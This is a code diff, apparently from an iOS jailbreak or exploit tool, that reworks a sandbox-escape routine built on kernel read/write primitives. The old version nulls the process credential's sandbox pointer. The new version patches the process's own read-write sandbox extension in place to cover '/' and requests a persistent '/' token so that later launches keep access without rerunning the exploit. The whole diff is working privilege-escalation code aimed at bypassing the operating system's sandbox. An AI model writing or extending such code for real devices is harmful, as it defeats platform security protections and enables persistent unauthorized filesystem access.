@@ -184,8 +184,8 @@ static BOOL VSSandboxAllowsProtectedWrites(void) {
 }
 
 static BOOL VSConsumeTokens(NSDictionary<NSString *, NSString *> *tokens) {
-    // After krw_sandbox_drop the cred label has no sandbox; consuming an
-    // extension at that point is unnecessary and must not be attempted.
+    // After the own-extension in-place patch the sandbox is already open for
+    // "/"; do not consume a cached token that a later launch may still need.
     if (VSSandboxAllowsProtectedWrites()) {
         VSNote(@"Sandbox is already dropped for this process; token consumption skipped.");
         return YES;
@@ -442,28 +442,22 @@ static int VSSandboxEscapeLocked(void) {
         }
 
         NSString *failure = nil;
+        // Patch this process's real read-write extension in place to "/"
+        // (data buffer + length only; no cred/label/list writes). The handle
+        // stays active for the rest of the process. A "/" token is requested
+        // only so a later launch can restore access without the exploit.
         NSDictionary<NSString *, NSString *> *tokens = krw_sandbox_issue_tokens(
-            @[@"/", @"/private/var"], logger, &failure);
-        // The process-lifetime bypass: NULL the cred label's sandbox pointer
-        // after the patched extension handle has been released. If this
-        // succeeds no extension consume/release may run afterwards.
-        NSString *dropFailure = nil;
-        BOOL dropped = krw_sandbox_drop(logger, &dropFailure);
+            @[@"/"], logger, &failure);
         int closed = krw_deinit();
         VSNote([NSString stringWithFormat:@"krw_deinit=%d", closed]);
         VSRemoveStateFile(kAttemptsFile);
-        if (!tokens.count && !dropped) {
+        if (!tokens) {
             NSInteger failures = VSNoteFailure(YES);
             NSString *hint = failures >= 2
                 ? @" Reboot, wait about two minutes after unlocking, then retry."
                 : @"";
-            NSString *why = failure ?: dropFailure ?: @"unknown";
-            if (failure && dropFailure) {
-                why = [NSString stringWithFormat:@"tokens: %@; sandbox drop: %@",
-                    failure, dropFailure];
-            }
             VSRecordStatus([NSString stringWithFormat:@"No sandbox bypass: %@%@",
-                why, hint]);
+                failure ?: @"unknown", hint]);
             return -2;
         }
 
@@ -480,13 +474,12 @@ static int VSSandboxEscapeLocked(void) {
         VSNote([NSString stringWithFormat:@"Sandbox probes: %@", probe]);
         if (escaped) {
             VSRecordStatus([NSString stringWithFormat:
-                @"OK: %@; protected write probes: %@",
-                dropped ? @"process sandbox dropped" : @"sandbox tokens consumed",
+                @"OK: process extension opened for /; protected write probes: %@",
                 probe]);
         } else {
             VSRecordStatus([NSString stringWithFormat:
-                @"Sandbox bypass failed (drop=%@ tokens=%lu): %@",
-                dropped ? @"yes" : @"no", (unsigned long)tokens.count, probe]);
+                @"Sandbox extension opened but probes failed (tokens=%lu): %@",
+                (unsigned long)tokens.count, probe]);
         }
         return escaped ? 0 : -3;
     }
